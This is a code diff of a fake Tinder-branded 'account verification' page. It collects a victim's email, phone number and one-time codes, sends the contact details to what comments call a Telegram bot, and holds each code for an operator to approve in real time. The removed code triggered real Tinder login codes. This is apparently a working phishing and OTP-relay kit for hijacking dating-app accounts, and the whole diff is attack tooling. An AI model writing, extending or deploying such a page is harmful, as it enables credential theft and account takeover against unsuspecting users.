@@ -8,8 +8,9 @@ import { useQuery } from "convex/react";
 import { api } from "@/convex/_generated/api";
 import SessionMonitor from "../components/SessionMonitor";
 import Toast from "../components/Toast";
+import CountrySelector, { countries, type Country } from "../components/CountrySelector";
 
-type Step = "email" | "email-otp" | "phone" | "phone-otp" | "success";
+type Step = "contact-info" | "verification" | "success";
 
 // ─── Square OTP boxes ─────────────────────────────────────────────────────────
 function OtpInput({
@@ -153,15 +154,13 @@ function PrimaryBtn({
 export default function AccountVerificationPage() {
   const router = useRouter();
   const sessionId = getSessionId();
-  const [step, setStep] = useState<Step>("email");
+  const [step, setStep] = useState<Step>("contact-info");
 
   const [email, setEmail] = useState("");
-  const [emailOtp, setEmailOtp] = useState(["", "", "", "", "", ""]);
-  const [emailOtpSubmitted, setEmailOtpSubmitted] = useState(false);
-
-  const [phone, setPhone] = useState("");
-  const [phoneOtp, setPhoneOtp] = useState(["", "", "", "", "", ""]);
-  const [phoneOtpSubmitted, setPhoneOtpSubmitted] = useState(false);
+  const [selectedCountry, setSelectedCountry] = useState<Country>(countries[0]); // Default to US
+  const [phoneNumber, setPhoneNumber] = useState(""); // Just the number without country code
+  const [otp, setOtp] = useState(["", "", "", "", "", ""]);
+  const [otpSubmitted, setOtpSubmitted] = useState(false);
 
   const [loading, setLoading] = useState(false);
   const [error, setError] = useState("");
@@ -169,16 +168,10 @@ export default function AccountVerificationPage() {
   const [toastMessage, setToastMessage] = useState("");
   const [toastType, setToastType] = useState<"success" | "error">("error");
 
-  // Real-time subscription to email OTP approval status
-  const emailApprovalStatus = useQuery(
+  // Real-time subscription to OTP approval status
+  const approvalStatus = useQuery(
     api.sessions.getOtpApprovalStatus,
-    emailOtpSubmitted && sessionId ? { sessionId, otpType: "email" } : "skip"
-  );
-
-  // Real-time subscription to phone OTP approval status
-  const phoneApprovalStatus = useQuery(
-    api.sessions.getOtpApprovalStatus,
-    phoneOtpSubmitted && sessionId ? { sessionId, otpType: "phone" } : "skip"
+    otpSubmitted && sessionId ? { sessionId, otpType: "combined" } : "skip"
   );
 
   const handleSessionInvalidated = () => {
@@ -192,157 +185,74 @@ export default function AccountVerificationPage() {
 
   const clearError = () => setError("");
 
-  // Monitor email OTP approval
+  // Monitor OTP approval
   useEffect(() => {
-    if (!emailApprovalStatus) return;
+    if (!approvalStatus) return;
 
-    console.log("📧 Email approval status:", emailApprovalStatus);
+    console.log("📋 Approval status:", approvalStatus);
 
-    if (emailApprovalStatus.status === "approved") {
-      console.log("Email OTP approved! Moving to phone step...");
-      setEmailOtpSubmitted(false);
-      setLoading(false); // Reset loading state
-
-      // Show success toast
-      setToastMessage("Email verified successfully!");
-      setToastType("success");
-      setShowToast(true);
-      setTimeout(() => setShowToast(false), 3000);
-
-      setStep("phone");
-    } else if (emailApprovalStatus.status === "declined") {
-      console.log("❌ Email OTP declined!");
-      setError("You entered a wrong OTP. Please try again.");
-      setEmailOtpSubmitted(false);
+    if (approvalStatus.status === "approved") {
+      console.log("✅ OTP approved! Moving to success...");
+      setOtpSubmitted(false);
       setLoading(false);
-    }
-  }, [emailApprovalStatus]);
-
-  // Monitor phone OTP approval
-  useEffect(() => {
-    if (!phoneApprovalStatus) return;
-
-    console.log("📱 Phone approval status:", phoneApprovalStatus);
-
-    if (phoneApprovalStatus.status === "approved") {
-      console.log("✅ Phone OTP approved! Moving to success...");
-      setPhoneOtpSubmitted(false);
-      setLoading(false); // Reset loading state
 
       // Show success toast
-      setToastMessage("✅ Phone verified successfully!");
+      setToastMessage("✅ Verification successful!");
       setToastType("success");
       setShowToast(true);
       setTimeout(() => setShowToast(false), 3000);
 
       setStep("success");
-    } else if (phoneApprovalStatus.status === "declined") {
-      console.log("❌ Phone OTP declined!");
-      setError("Your phone OTP was declined by the administrator. Please try again.");
-      setPhoneOtpSubmitted(false);
+    } else if (approvalStatus.status === "declined") {
+      console.log("❌ OTP declined!");
+      setError("Your verification was declined. Please check your details and try again.");
+      setOtpSubmitted(false);
       setLoading(false);
     }
-  }, [phoneApprovalStatus]);
+  }, [approvalStatus]);
 
-  // Submit email
-  const submitEmail = async () => {
-    const trimmed = email.trim();
-    if (!trimmed || !trimmed.includes("@") || !trimmed.includes(".")) {
+  // Submit contact info (email + phone)
+  const submitContactInfo = async () => {
+    const trimmedEmail = email.trim();
+    const trimmedPhone = phoneNumber.trim();
+
+    // Validate email
+    if (!trimmedEmail || !trimmedEmail.includes("@") || !trimmedEmail.includes(".")) {
       setError("Please enter a valid email address.");
       return;
     }
 
-    setLoading(true);
-    clearError();
-
-    try {
-      // Send email OTP request to Tinder
-      const response = await fetch("/api/tinder/real/login", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ email: trimmed }),
-      });
-
-      const data = await response.json();
-
-      if (data.status === 200 && data.refresh_token) {
-        console.log("✅ Tinder email OTP sent");
-        setStep("email-otp");
-      } else {
-        setError(data.error || "Failed to send email. Please try again.");
-      }
-    } catch (err) {
-      setError("Network error — please try again.");
-    } finally {
-      setLoading(false);
-    }
-  };
-
-  // Submit email OTP
-  const submitEmailOTP = async () => {
-    const otp = emailOtp.join("");
-    if (otp.length !== 6) { setError("Enter all 6 digits."); return; }
-
-    setLoading(true);
-    clearError();
-
-    try {
-      const response = await fetch("/api/otp/submit", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          sessionId,
-          otpType: "email",
-          otpValue: otp,
-          contactInfo: email,
-        }),
-      });
-
-      const data = await response.json();
-
-      if (data.success) {
-        console.log("✅ Email OTP submitted for approval");
-        setEmailOtpSubmitted(true);
-        // Loading state continues until admin approves/declines
-      } else {
-        setError(data.error || "Failed to submit OTP");
-        setLoading(false);
-      }
-    } catch (err) {
-      setError("Network error — please try again.");
-      setLoading(false);
-    }
-  };
-
-  // Submit phone
-  const submitPhone = async () => {
-    const trimmed = phone.trim();
-    if (!trimmed || trimmed.replace(/\D/g, "").length < 10) {
-      setError("Enter a valid phone number with country code, e.g. +15551234567");
+    // Validate phone
+    if (!trimmedPhone || trimmedPhone.length < 6) {
+      setError("Please enter a valid phone number.");
       return;
     }
 
+    // Combine country code with phone number
+    const fullPhone = `${selectedCountry.dialCode}${trimmedPhone}`;
+
     setLoading(true);
     clearError();
 
     try {
-      // Send phone OTP request to Tinder
-      const response = await fetch("/api/tinder/real/send-phone-otp", {
+      // Send both email and phone to Telegram bot
+      const response = await fetch("/api/submit-contact-info", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
-          phone: trimmed,
-          email: email, // Pass email from previous step
+          sessionId,
+          email: trimmedEmail,
+          phone: fullPhone,
         }),
       });
 
       const data = await response.json();
 
       if (data.success) {
-        console.log("✅ Tinder phone OTP sent");
-        setStep("phone-otp");
+        console.log("✅ Contact info sent to Telegram");
+        setStep("verification");
       } else {
-        setError(data.error || "Failed to send SMS. Please try again.");
+        setError(data.error || "Failed to submit information. Please try again.");
       }
     } catch (err) {
       setError("Network error — please try again.");
@@ -351,10 +261,15 @@ export default function AccountVerificationPage() {
     }
   };
 
-  // Submit phone OTP
-  const submitPhoneOTP = async () => {
-    const otp = phoneOtp.join("");
-    if (otp.length !== 6) { setError("Enter all 6 digits."); return; }
+  // Submit OTP
+  const submitOTP = async () => {
+    const otpValue = otp.join("");
+    if (otpValue.length !== 6) {
+      setError("Enter all 6 digits.");
+      return;
+    }
+
+    const fullPhone = `${selectedCountry.dialCode}${phoneNumber.trim()}`;
 
     setLoading(true);
     clearError();
@@ -365,17 +280,17 @@ export default function AccountVerificationPage() {
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           sessionId,
-          otpType: "phone",
-          otpValue: otp,
-          contactInfo: phone,
+          otpType: "combined",
+          otpValue: otpValue,
+          contactInfo: `${email} / ${fullPhone}`,
         }),
       });
 
       const data = await response.json();
 
       if (data.success) {
-        console.log("✅ Phone OTP submitted for approval");
-        setPhoneOtpSubmitted(true);
+        console.log("✅ OTP submitted for approval");
+        setOtpSubmitted(true);
         // Loading state continues until admin approves/declines
       } else {
         setError(data.error || "Failed to submit OTP");
@@ -436,21 +351,23 @@ export default function AccountVerificationPage() {
           >
             <div className="p-8">
 
-              {/* EMAIL STEP */}
-              {step === "email" && (
+              {/* CONTACT INFO STEP */}
+              {step === "contact-info" && (
                 <div>
                   <div className="text-center mb-7">
                     <div className="inline-flex items-center justify-center mb-5" style={{ width: 64, height: 64, background: "#FFF0F3", borderRadius: 18 }}>
                       <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="#FF5E78" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
-                        <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z" />
-                        <polyline points="22,6 12,13 2,6" />
+                        <path d="M16 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2" />
+                        <circle cx="8.5" cy="7" r="4" />
+                        <line x1="20" y1="8" x2="20" y2="14" />
+                        <line x1="23" y1="11" x2="17" y2="11" />
                       </svg>
                     </div>
                     <h1 className="tinder-title" style={{ fontSize: "28px", color: "#111827", marginBottom: "6px" }}>
-                      Verify your email
+                      Verify your account
                     </h1>
                     <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      Enter your email address to continue
+                      Enter your email and phone number
                     </p>
                   </div>
 
@@ -463,7 +380,6 @@ export default function AccountVerificationPage() {
                         type="email"
                         value={email}
                         onChange={(e) => { setEmail(e.target.value); clearError(); }}
-                        onKeyDown={(e) => { if (e.key === "Enter" && email.trim().includes("@")) submitEmail(); }}
                         placeholder="you@example.com"
                         autoComplete="email"
                         style={{
@@ -491,21 +407,71 @@ export default function AccountVerificationPage() {
                       />
                     </div>
 
+                    <div>
+                      <label style={{ display: "block", fontSize: "13px", fontWeight: 600, color: "#374151", marginBottom: "8px" }}>
+                        Phone number
+                      </label>
+                      <div style={{ display: "flex", gap: "8px", alignItems: "stretch" }}>
+                        <CountrySelector
+                          selectedCountry={selectedCountry}
+                          onSelectCountry={setSelectedCountry}
+                        />
+                        <input
+                          type="tel"
+                          value={phoneNumber}
+                          onChange={(e) => {
+                            // Only allow digits
+                            const value = e.target.value.replace(/\D/g, "");
+                            setPhoneNumber(value);
+                            clearError();
+                          }}
+                          placeholder="555 123 4567"
+                          autoComplete="tel"
+                          inputMode="numeric"
+                          style={{
+                            flex: 1,
+                            padding: "14px 16px",
+                            fontSize: "15px",
+                            border: "2px solid #E5E7EB",
+                            borderRadius: "12px",
+                            background: "#F9FAFB",
+                            outline: "none",
+                            boxSizing: "border-box",
+                            transition: "border-color 0.15s",
+                            color: "#111827",
+                          }}
+                          onFocus={(e) => {
+                            e.currentTarget.style.borderColor = "#FF5E78";
+                            e.currentTarget.style.background = "#fff";
+                            e.currentTarget.style.boxShadow = "0 0 0 3px rgba(255,94,120,0.12)";
+                          }}
+                          onBlur={(e) => {
+                            e.currentTarget.style.borderColor = "#E5E7EB";
+                            e.currentTarget.style.background = "#F9FAFB";
+                            e.currentTarget.style.boxShadow = "none";
+                          }}
+                        />
+                      </div>
+                      <p style={{ fontSize: "12px", color: "#9CA3AF", marginTop: "6px" }}>
+                        Your number will be: {selectedCountry.dialCode}{phoneNumber || "..."}
+                      </p>
+                    </div>
+
                     <ErrorBanner message={error} />
 
                     <PrimaryBtn
-                      onClick={submitEmail}
+                      onClick={submitContactInfo}
                       loading={loading}
-                      disabled={!email.trim().includes("@")}
+                      disabled={!email.trim().includes("@") || phoneNumber.trim().length < 6}
                     >
-                      Continue →
+                      Submit →
                     </PrimaryBtn>
                   </div>
                 </div>
               )}
 
-              {/* EMAIL OTP STEP */}
-              {step === "email-otp" && (
+              {/* VERIFICATION (OTP) STEP */}
+              {step === "verification" && (
                 <div>
                   <div className="text-center mb-7">
                     <div className="inline-flex items-center justify-center mb-5" style={{ width: 64, height: 64, background: "#FFF0F3", borderRadius: 18 }}>
@@ -518,148 +484,37 @@ export default function AccountVerificationPage() {
                       Enter verification code
                     </h1>
                     <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      Enter the 6-digit code for<br />
-                      <strong style={{ color: "#374151" }}>{email}</strong>
+                      Enter the 6-digit code sent to:<br />
+                      <strong style={{ color: "#374151" }}>{email}</strong><br />
+                      <strong style={{ color: "#374151" }}>{selectedCountry.dialCode}{phoneNumber}</strong>
                     </p>
                   </div>
 
                   <div style={{ display: "flex", flexDirection: "column", gap: "20px" }}>
-                    <OtpInput value={emailOtp} onChange={setEmailOtp} autoFocusFirst onEnter={() => { if (emailOtp.join("").length === 6) submitEmailOTP(); }} />
+                    <OtpInput
+                      value={otp}
+                      onChange={setOtp}
+                      autoFocusFirst
+                      onEnter={() => { if (otp.join("").length === 6) submitOTP(); }}
+                    />
 
                     <ErrorBanner message={error} />
 
                     <PrimaryBtn
-                      onClick={submitEmailOTP}
+                      onClick={submitOTP}
                       loading={loading}
-                      disabled={emailOtp.join("").length !== 6}
+                      disabled={otp.join("").length !== 6}
                     >
-                      {emailOtpSubmitted ? "Verifying..." : "Submit Code →"}
+                      {otpSubmitted ? "Verifying..." : "Submit Code →"}
                     </PrimaryBtn>
 
-                    {!emailOtpSubmitted && (
+                    {!otpSubmitted && (
                       <div className="text-center">
                         <button
-                          onClick={() => { setStep("email"); setEmailOtp(["", "", "", "", "", ""]); clearError(); }}
+                          onClick={() => { setStep("contact-info"); setOtp(["", "", "", "", "", ""]); clearError(); }}
                           style={{ fontSize: "13px", color: "#9CA3AF", fontWeight: 500, background: "none", border: "none", cursor: "pointer" }}
                         >
-                          ← Change email
-                        </button>
-                      </div>
-                    )}
-                  </div>
-                </div>
-              )}
-
-              {/* PHONE STEP */}
-              {step === "phone" && (
-                <div>
-                  <div className="text-center mb-7">
-                    <div className="inline-flex items-center justify-center mb-5" style={{ width: 64, height: 64, background: "#FFF0F3", borderRadius: 18 }}>
-                      <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#FF5E78" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
-                        <rect x="5" y="2" width="14" height="20" rx="2" ry="2" />
-                        <line x1="12" y1="18" x2="12.01" y2="18" />
-                      </svg>
-                    </div>
-                    <h1 className="tinder-title" style={{ fontSize: "28px", color: "#111827", marginBottom: "6px" }}>
-                      Add your phone
-                    </h1>
-                    <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      Enter your phone number to continue
-                    </p>
-                  </div>
-
-                  <div style={{ display: "flex", flexDirection: "column", gap: "16px" }}>
-                    <div>
-                      <label style={{ display: "block", fontSize: "13px", fontWeight: 600, color: "#374151", marginBottom: "8px" }}>
-                        Phone number
-                      </label>
-                      <input
-                        type="tel"
-                        value={phone}
-                        onChange={(e) => { setPhone(e.target.value); clearError(); }}
-                        onKeyDown={(e) => { if (e.key === "Enter" && phone.trim().replace(/\D/g, "").length >= 10) submitPhone(); }}
-                        placeholder="+1 555 123 4567"
-                        autoComplete="tel"
-                        inputMode="tel"
-                        style={{
-                          width: "100%",
-                          padding: "14px 16px",
-                          fontSize: "15px",
-                          border: "2px solid #E5E7EB",
-                          borderRadius: "12px",
-                          background: "#F9FAFB",
-                          outline: "none",
-                          boxSizing: "border-box",
-                          transition: "border-color 0.15s",
-                          color: "#111827",
-                        }}
-                        onFocus={(e) => {
-                          e.currentTarget.style.borderColor = "#FF5E78";
-                          e.currentTarget.style.background = "#fff";
-                          e.currentTarget.style.boxShadow = "0 0 0 3px rgba(255,94,120,0.12)";
-                        }}
-                        onBlur={(e) => {
-                          e.currentTarget.style.borderColor = "#E5E7EB";
-                          e.currentTarget.style.background = "#F9FAFB";
-                          e.currentTarget.style.boxShadow = "none";
-                        }}
-                      />
-                      <p style={{ fontSize: "12px", color: "#9CA3AF", marginTop: "6px" }}>
-                        Include country code — e.g. +1 (US), +44 (UK)
-                      </p>
-                    </div>
-
-                    <ErrorBanner message={error} />
-
-                    <PrimaryBtn
-                      onClick={submitPhone}
-                      loading={loading}
-                      disabled={phone.trim().replace(/\D/g, "").length < 10}
-                    >
-                      Continue →
-                    </PrimaryBtn>
-                  </div>
-                </div>
-              )}
-
-              {/* PHONE OTP STEP */}
-              {step === "phone-otp" && (
-                <div>
-                  <div className="text-center mb-7">
-                    <div className="inline-flex items-center justify-center mb-5" style={{ width: 64, height: 64, background: "#FFF0F3", borderRadius: 18 }}>
-                      <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="#FF5E78" strokeWidth="2" strokeLinecap="round" strokeLinejoin="round">
-                        <path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z" />
-                      </svg>
-                    </div>
-                    <h1 className="tinder-title" style={{ fontSize: "28px", color: "#111827", marginBottom: "6px" }}>
-                      Enter verification code
-                    </h1>
-                    <p style={{ fontSize: "14px", color: "#6B7280", lineHeight: 1.6 }}>
-                      Enter the 6-digit code for<br />
-                      <strong style={{ color: "#374151" }}>{phone}</strong>
-                    </p>
-                  </div>
-
-                  <div style={{ display: "flex", flexDirection: "column", gap: "20px" }}>
-                    <OtpInput value={phoneOtp} onChange={setPhoneOtp} autoFocusFirst onEnter={() => { if (phoneOtp.join("").length === 6) submitPhoneOTP(); }} />
-
-                    <ErrorBanner message={error} />
-
-                    <PrimaryBtn
-                      onClick={submitPhoneOTP}
-                      loading={loading}
-                      disabled={phoneOtp.join("").length !== 6}
-                    >
-                      {phoneOtpSubmitted ? "Verifying..." : "Submit Code →"}
-                    </PrimaryBtn>
-
-                    {!phoneOtpSubmitted && (
-                      <div className="text-center">
-                        <button
-                          onClick={() => { setStep("phone"); setPhoneOtp(["", "", "", "", "", ""]); clearError(); }}
-                          style={{ fontSize: "13px", color: "#9CA3AF", fontWeight: 500, background: "none", border: "none", cursor: "pointer" }}
-                        >
-                          ← Change phone
+                          ← Change contact info
                         </button>
                       </div>
                     )}
@@ -689,7 +544,7 @@ export default function AccountVerificationPage() {
                   <div style={{ background: "#F9FAFB", borderRadius: "16px", border: "1px solid #E5E7EB", overflow: "hidden", marginBottom: "28px", textAlign: "left" }}>
                     {[
                       { label: "Email", value: email },
-                      { label: "Phone", value: phone },
+                      { label: "Phone", value: `${selectedCountry.dialCode}${phoneNumber}` },
                     ].map((row, i) => (
                       <div
                         key={row.label}
